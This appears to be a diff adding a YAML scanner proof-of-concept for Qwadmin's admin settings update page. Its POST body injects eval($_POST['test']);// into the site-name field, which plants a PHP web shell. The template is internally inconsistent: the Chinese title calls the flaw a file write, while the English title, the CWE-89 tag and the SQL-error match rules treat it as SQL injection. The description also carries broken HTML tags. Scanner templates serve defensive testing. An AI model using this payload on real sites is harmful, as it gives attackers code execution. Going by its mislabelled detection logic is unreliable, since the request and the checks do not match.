@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2582
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /index.php/Qwadmin/Setting/update.html
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      sitename=123
+      eval%28%24_POST%5B%27test%27%5D%29%3B%2F%2F&title=&keywords=&description=&footer=&test=%E6%B5%8B%E8%AF%95
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Qwadmin_后台文件写入
+    Description: |-
+      font style="color:rgb(51, 51, 51);"Qwadmin系统的应用场景广泛，包括网站建设（适用于政府、学校、企业或新闻门户网站），小程序制作（如微官网、微商城等），APP内容数据支持，以及作为/fontB/S应用框架font style="color:rgb(51, 51, 51);"的基础框架，提供完善的用户权限体系和UI界面库，节省开发周期。/font
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: ●FOFA:body="/Public/qwadmin/js/jquery.js"
+  en:
+    Name: Qwadmin SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Qwadmin
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/08e2be443773fe604020f960d46c9446
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
